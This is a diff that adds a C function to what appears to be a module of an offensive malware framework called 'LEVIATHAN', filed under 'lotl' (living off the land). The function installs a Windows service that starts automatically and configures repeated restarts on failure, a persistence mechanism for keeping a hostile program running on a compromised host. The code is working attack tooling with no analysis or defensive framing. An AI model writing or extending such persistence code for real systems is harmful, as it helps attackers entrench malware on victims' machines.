@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — lotl/service_create.c
+#include "../include/leviathan.h"
+void lotl_create_service(const char*n,const char*p){SC_HANDLE sc=OpenSCManagerA(0,0,SC_MANAGER_CREATE_SERVICE);if(!sc)return;SC_HANDLE sv=CreateServiceA(sc,n,n,SERVICE_ALL_ACCESS,SERVICE_WIN32_OWN_PROCESS,SERVICE_AUTO_START,SERVICE_ERROR_RESTART,p,0,0,0,0,0);if(sv){SERVICE_FAILURE_ACTIONS sfa={0};SC_ACTION a[3]={{SC_ACTION_RESTART,60000},{SC_ACTION_RESTART,60000},{SC_ACTION_RESTART,60000}};sfa.dwResetPeriod=86400;sfa.cActions=3;sfa.lpsaActions=a;ChangeServiceConfig2A(sv,SERVICE_CONFIG_FAILURE_ACTIONS,&sfa);CloseServiceHandle(sv);}CloseServiceHandle(sc);}
